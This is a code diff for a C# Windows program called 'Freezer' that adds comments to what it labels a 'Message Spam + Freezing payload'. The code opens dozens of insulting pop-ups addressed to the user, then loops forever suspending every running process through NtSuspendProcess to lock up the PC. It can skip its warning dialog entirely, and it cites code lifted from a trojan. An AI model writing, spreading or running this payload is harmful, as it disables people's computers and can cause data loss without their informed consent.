@@ -9,8 +9,11 @@ namespace Freezer
 {
     internal class Program
     {
+        // Use P/Invokes to import NtSuspendProcess (which is what Freezer uses to freeze processes)
         [DllImport("ntdll.dll")]
         public static extern void NtSuspendProcess(IntPtr processHandle);
+
+        // Declare variable so that it is easier to suspend processes.
         public static void FreezeProcess(Process p)
         {
             IntPtr handle;
@@ -19,22 +22,27 @@ namespace Freezer
             p.Dispose();
         }
 
+        // Message Spam + Freezing payload
         static void payload()
         {
             Random rand = new Random();
 
-            for (int i = 0; i < rand.Next(50, 128); i++)
+            // Spam 50-128 messages.
+            for (int i = 0; i < rand.Next(50, 129); i++)
             {
                 new Thread(() => MessageBox.Show("Your PC is gonna be unresponsive you DUMBASS!", $"Dear {Environment.UserName}", MessageBoxButtons.OK, MessageBoxIcon.Error)).Start();
             }
 
+            // Forever enumerate all current processes
             while (true)
             {
+                // This code is taken from a decompiled version of TaskILL--A trojan which ejects the C drive should the user open up Task Manager or CMD.
                 foreach (Process p in Process.GetProcesses())
                 {
+                    // This is the point where the PC freezes
                     if (p.ProcessName != "Freezer")
                     {
-                        try { FreezeProcess(p); } catch { }
+                        try { FreezeProcess(p); } catch { } // Attempts to suspend processes. The catch hides errors.
                     }
                 }
             }
@@ -56,6 +64,7 @@ namespace Freezer
                         $"This program finds every process running on this computer and attempts to freeze it. \n\n" +
                         $"Despite it not being destructive in nature, it could potentially cause data loss if you are not careful enough.\n\nPress OK to continue on.";
 
+                    // If OK is pressed, go to payload, otherwise exit.
                     if (MessageBox.Show(w, $"A warning to {Environment.UserName}", MessageBoxButtons.OKCancel, MessageBoxIcon.Information) == DialogResult.OK)
                     {
                         payload();
@@ -63,7 +72,7 @@ namespace Freezer
                 }
                 else
                 {
-                    payload();
+                    payload(); // If the warning is disabled, go to payload
                 }
             }
         }
